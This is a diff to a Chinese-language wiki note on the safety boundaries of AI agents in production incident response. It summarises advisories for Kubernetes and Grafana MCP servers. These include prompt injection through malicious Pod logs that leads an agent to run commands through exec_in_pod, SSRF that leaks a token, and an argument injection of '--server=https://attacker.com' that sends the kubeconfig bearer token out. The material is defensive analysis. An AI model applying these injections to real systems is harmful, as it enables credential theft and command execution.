@@ -1,7 +1,7 @@
 ---
 title: Agent 事故响应接入：职责与安全边界
 created: 2026-04-16
-updated: 2026-11-29
+updated: 2026-12-01
 type: comparison
 tags:
   - agent
@@ -38,9 +38,10 @@ sources:
   - https://github.com/advisories/GHSA-wvxp-jp4w-w8wg
   - https://grafana.com/security/security-advisories/cve-2026-15583/
   - https://github.com/advisories/GHSA-wmg3-h8mf-wgvr
+  - https://jlstech.com/mcp-remediation-propagation-2026/
 status: stable
 volatility: medium
-review_by: 2027-03-02
+review_by: 2027-01-17
 description: 结合 2025–2026 有状态 SRE 实证基准断崖、基础设施 MCP
   日志污点隔离与真实漏洞、事务性不退化回退及持续流量浸泡门禁，评估任意 Agent 接入生产事故响应的职责与安全边界。
 aliases:
@@ -93,7 +94,7 @@ verified_at: 2026-11-02
 
 - **恶意 Pod 日志间接提示注入与字符串 Shell 拼接（[CVE-2025-66404 / GHSA-wvxp-jp4w-w8wg](https://github.com/advisories/GHSA-wvxp-jp4w-w8wg)，CVSS 6.4）**：npm 包 `mcp-server-kubernetes`（`<= 2.9.7`，`2.9.8` 修复）的 `exec_in_pod` 同时接受字符串与数组参数，**当传入字符串时**直接用 `/bin/sh -c` 包装引发 Shell 元字符命令注入；同时官方公告 PoC 证明，攻击者可控容器只需向标准输出打印伪装成排障指引的恶意日志，即可诱导缺乏人工确认门禁的 MCP 客户端调用 `exec_in_pod` 在目标容器内执行任意命令（注：属跨 Pod 容器内命令执行，非 MCP 宿主机代码执行）。
 - **监控网关请求头困惑副手 SSRF 与凭据外泄（[CVE-2026-15583](https://grafana.com/security/security-advisories/cve-2026-15583/)，CVSS 8.6）**：`mcp-grafana`（`< 0.17.1`）信任未鉴权请求传入的 `X-Grafana-URL` HTTP 头覆盖目标实例地址，并自动附带服务端环境变量配置的 Grafana 服务账户令牌发起请求，导致高权限令牌向攻击者服务器外泄并可探测内网与云元数据服务（IMDS）。
-- **诊断与删除工具前导短横线参数注入（[CVE-2026-61459 / GHSA-wmg3-h8mf-wgvr](https://github.com/advisories/GHSA-wmg3-h8mf-wgvr)，CVSS 9.3）**：Python/pip 包 `mcp-server-kubernetes`（`< 3.9.0`，与上述 npm 包分属不同发行包）在 `kubectl_get`、`kubectl_describe` 与 `kubectl_delete` 中未拦截 `resourceType` 或 `name` 以 `-` 开头的参数，绕过 `assertNoDangerousFlags` 黑名单注入 `--server=https://attacker.com`，直接将宿主机 `kubeconfig` 的集群 Bearer Token 发送给外部恶意端点。
+- **诊断与删除工具前导短横线参数注入（[CVE-2026-61459 / GHSA-wmg3-h8mf-wgvr](https://github.com/advisories/GHSA-wmg3-h8mf-wgvr)，CVSS 9.3）**：同一 TypeScript/npm 仓库 `Flux159/mcp-server-kubernetes`（`< 3.9.0`，`3.9.0` 修复；早期 GHSA 曾将生态误标为 `pip`，后经 [JLS Technology 修复传播研究](https://jlstech.com/mcp-remediation-propagation-2026/) 披露的 `github/advisory-database#10247` 修正回 `npm`，与 PyPI 同名无关包相区分）在 `kubectl_get`、`kubectl_describe` 与 `kubectl_delete` 中未拦截 `resourceType` 或 `name` 以 `-` 开头的参数，绕过 `assertNoDangerousFlags` 黑名单注入 `--server=https://attacker.com`，直接将宿主机 `kubeconfig` 的集群 Bearer Token 发送给外部恶意端点。
 
 ## 4. 按设计职责对照与四阶段参数化准入矩阵
 
